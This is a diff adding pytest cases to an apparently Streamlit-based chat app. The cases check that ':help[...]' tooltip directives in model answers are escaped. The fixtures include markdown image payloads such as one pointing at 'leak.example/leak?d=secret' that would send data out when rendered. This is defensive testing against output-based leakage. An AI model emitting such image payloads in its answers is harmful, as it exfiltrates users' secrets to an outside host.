@@ -290,6 +290,52 @@ def test_other_code_is_shown_as_it_is(app, monkeypatch, answer):
     assert not app.exception
 
 
+# Streamlit shows :help[text] as a help icon, and its tooltip shows the text, with its escapes
+# read, as Markdown again: this one loads the image when the icon is hovered. (An http:// URL
+# would be a link in the text, and a port a directive, and then the tooltip shows nothing.)
+HELP_IMAGE = "!\\[x\\](//leak.example/leak?d=secret)"
+
+
+# An escaped colon makes the directive plain text, and every colon of a run before help is escaped
+@pytest.mark.parametrize("answer, expected", [
+    (f":help[{HELP_IMAGE}]", f"\\:help[{HELP_IMAGE}]"),
+    (f"Note :help[{HELP_IMAGE}] here", f"Note \\:help[{HELP_IMAGE}] here"),
+    (f"see:help[{HELP_IMAGE}]", f"see\\:help[{HELP_IMAGE}]"),
+    (f"- :help[{HELP_IMAGE}]", f"- \\:help[{HELP_IMAGE}]"),
+    (f"# Title :help[{HELP_IMAGE}]", f"# Title \\:help[{HELP_IMAGE}]"),
+    (f"[see :help[{HELP_IMAGE}]](https://example.com)", f"[see \\:help[{HELP_IMAGE}]](https://example.com)"),
+    # a text directive can follow an escaped colon, and a colon after an escaped backslash isn't escaped
+    (f"\\::help[{HELP_IMAGE}]", f"\\:\\:help[{HELP_IMAGE}]"),
+    (f"\\\\:help[{HELP_IMAGE}]", f"\\\\\\:help[{HELP_IMAGE}]"),
+    (f"\\\\\\::help[{HELP_IMAGE}]", f"\\\\\\:\\:help[{HELP_IMAGE}]"),
+    (f"::help[{HELP_IMAGE}]", f"\\:\\:help[{HELP_IMAGE}]"),
+    (f":::help[{HELP_IMAGE}]\ntext\n:::", f"\\:\\:\\:help[{HELP_IMAGE}]\ntext\n:::"),
+    (f":::help\n{HELP_IMAGE}\n:::", f"\\:\\:\\:help\n{HELP_IMAGE}\n:::"),
+    # code shows the backslash
+    (f"Run `:help[x]` for {ESCAPED}", f"Run `\\:help[x]` for {ESCAPED}"),
+], ids=["help", "in-a-sentence", "after-a-word", "in-a-list", "in-a-heading", "in-a-link",
+        "after-an-escaped-colon", "after-an-escaped-backslash", "after-both", "leaf", "container",
+        "container-without-text", "in-code"])
+def test_help_tooltips_are_shown_as_text(app, monkeypatch, answer, expected):
+    get_answer(app, monkeypatch, answer)
+
+    assert shown(app) == [expected]
+    assert not app.exception
+
+
+# Other colons and directives, and :help with no text, which shows an icon with an empty tooltip
+@pytest.mark.parametrize("answer", [
+    f"At 10:30, note: see :material/home: and :red[colored text] {ESCAPED}",
+    f"In Vim, type :help or :help options. {ESCAPED}",
+    f"Write \\:help[x] for a help icon, or :helpful[x] and :HELP[x]. {ESCAPED}",
+])
+def test_other_colons_are_shown_as_they_are(app, monkeypatch, answer):
+    get_answer(app, monkeypatch, answer)
+
+    assert shown(app) == [answer]
+    assert not app.exception
+
+
 def test_kb_errors_are_shown_as_code(app, monkeypatch):
     # An error can repeat what was sent: here the name of a page put into kb/user_corpus by hand
     name = "![x](https:127.0.0.1:9999?d=secret).md"
